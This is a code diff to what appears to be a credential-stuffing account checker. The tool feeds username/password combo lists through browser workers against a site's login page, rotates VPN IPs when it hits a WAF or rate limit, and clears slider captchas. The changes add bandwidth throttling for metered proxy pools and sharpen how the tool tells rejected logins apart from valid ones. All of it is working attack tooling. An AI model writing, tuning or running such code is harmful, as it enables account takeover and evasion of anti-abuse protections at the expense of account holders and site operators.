@@ -57,6 +57,16 @@ _lookup_exec = None
 _BG_TASKS: set[asyncio.Task] = set()
 _INIT_RESOLVER_HOSTS: set[str] = set()
 _BROWSER_MOUSE_LOCKS: "weakref.WeakKeyDictionary[object, asyncio.Lock]" = weakref.WeakKeyDictionary()
+_METERED_BOOT_SEMS: "weakref.WeakKeyDictionary[object, asyncio.Semaphore]" = weakref.WeakKeyDictionary()
+
+def _get_metered_boot_sem() -> asyncio.Semaphore:
+    """Limit concurrent cold context boots on metered 10 Mbps pools to avoid bandwidth stampedes."""
+    loop = asyncio.get_running_loop()
+    sem = _METERED_BOOT_SEMS.get(loop)
+    if sem is None:
+        sem = asyncio.Semaphore(2)
+        _METERED_BOOT_SEMS[loop] = sem
+    return sem
 
 def _track_bg_task(coro) -> asyncio.Task:
     t = asyncio.create_task(coro)
@@ -4923,18 +4933,16 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                 }
                 el = el.parentElement;
             }
-            const errEls = document.querySelectorAll('.error-tip, .el-form-item__error, .el-message--error');
+            const errEls = document.querySelectorAll('.input.error, input.error, .error-tip, .el-form-item__error, .el-message--error');
             for (const errEl of errEls) {
                 const cs = getComputedStyle(errEl);
-                if (errEl.getBoundingClientRect().width > 0 && cs.display !== 'none' && cs.visibility !== 'hidden' && (errEl.textContent || '').trim().length > 0) {
-                    return true;
+                if (errEl.getBoundingClientRect().width > 0 && cs.display !== 'none' && cs.visibility !== 'hidden') {
+                    // mtacc marks invalid inputs with .input.error directly without populating textContent
+                    if (errEl.classList.contains('error') && (errEl.tagName === 'INPUT' || errEl.classList.contains('input'))) {
+                        return true;
+                    }
+                    if ((errEl.textContent || '').trim().length > 0) return true;
                 }
-            }
-            // Only fall back to .content-but-no if Vue form isn't mounted at all; otherwise formComp/error-tip is authoritative.
-            if (!formComp) {
-                const btnEl = document.querySelector('.content-but');
-                const pwdEl = document.querySelector('input[type="password"]');
-                if (btnEl && btnEl.classList.contains('content-but-no') && pwdEl && (pwdEl.value || '').length > 0) return true;
             }
             return false;
         }"""
@@ -4998,13 +5006,6 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     if (not getattr(page, '_obv_warmed', False)) and hasattr(page, 'wait_for_load_state'):
                         with contextlib.suppress(Exception):
                             await page.wait_for_load_state('networkidle', timeout=5000)
-                        for _ in range(15):
-                            try:
-                                if await page.evaluate("() => { let el = document.querySelector('.content-but'); while(el){ if(el.__vue__ && el.__vue__.submit) return true; el=el.parentElement; } return false; }"):
-                                    break
-                            except Exception:
-                                break
-                            await asyncio.sleep(0.1)
                     await email_input.fill(user)
                     await pwd_input.fill(passw)
                     await asyncio.sleep(0.05)
@@ -5012,15 +5013,18 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     if btn:
                         _cls = (await btn.get_attribute('class')) or ''
                         if 'content-but-no' in _cls:
-                            _has_real_fmt_err = False
-                            try:
-                                _has_real_fmt_err = bool(await page.evaluate(_client_err_js))
-                            except Exception:
-                                _has_real_fmt_err = True
-                            if _has_real_fmt_err:
-                                with contextlib.suppress(Exception):
-                                    page._obv_warmed = True
-                                return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
+                            for _ in range(6):
+                                try:
+                                    if await page.evaluate(_client_err_js):
+                                        with contextlib.suppress(Exception):
+                                            page._obv_warmed = True
+                                        return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
+                                except Exception:
+                                    break
+                                await asyncio.sleep(0.08)
+                                _cls = (await btn.get_attribute('class')) or ''
+                                if 'content-but-no' not in _cls:
+                                    break
                         try:
                             await btn.click(timeout=3000)
                         except Exception:
@@ -7591,12 +7595,14 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 return False
             seen_ep = vpn_coord.epoch if vpn_coord else 0
             try:
-                if await open_context_and_page(rotate_ip=(rotate_ip or t > 0)):
-                    if await ensure_slider_cleared():
-                        return True
-                    if vpn_coord and t >= (tries - 1):
-                        stats['waf'] += 1
-                        await vpn_coord.on_waf_or_rate(seen_ep, 'init_slider', browser_state, stats)
+                _boot_cm = _get_metered_boot_sem() if is_metered_slot else contextlib.nullcontext()
+                async with _boot_cm:
+                    if await open_context_and_page(rotate_ip=(rotate_ip or t > 0)):
+                        if await ensure_slider_cleared():
+                            return True
+                        if vpn_coord and t >= (tries - 1):
+                            stats['waf'] += 1
+                            await vpn_coord.on_waf_or_rate(seen_ep, 'init_slider', browser_state, stats)
             except Exception as _re:
                 _last_ctx_err = _last_ctx_err or f"open:{type(_re).__name__}:{str(_re)[:24]}"
                 if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
@@ -7648,7 +7654,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     try:
                         with contextlib.suppress(Exception):
                             p_tgt._obv_warmed = False
-                        await p_tgt.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=12000)
+                        await p_tgt.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=(25000 if _METER_PROXY is not None else 12000))
                         slider_cleared = False
                         if await ensure_slider_cleared(target_page=p_tgt):
                             return True
@@ -8176,6 +8182,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 lambda: (combo_q.pending <= 0) or bool(wave_limit and _checked_plus_pending() >= wave_limit) or bool(vpn_coord and vpn_coord.ovpn_failed) or bool(_VPNPOOL_CFG.get('api_lease_dead')),
             ):
                 return
+        if is_metered_slot and wid > 0 and not (wave_limit and _checked_plus_pending() >= wave_limit):
+            await asyncio.sleep(min(3.5, wid * 0.75))
         _boot_tries = 2 if is_metered_slot else 4
         _boot_ok = await _open_ready_ctx(max_tries=_boot_tries)
         if not _boot_ok:
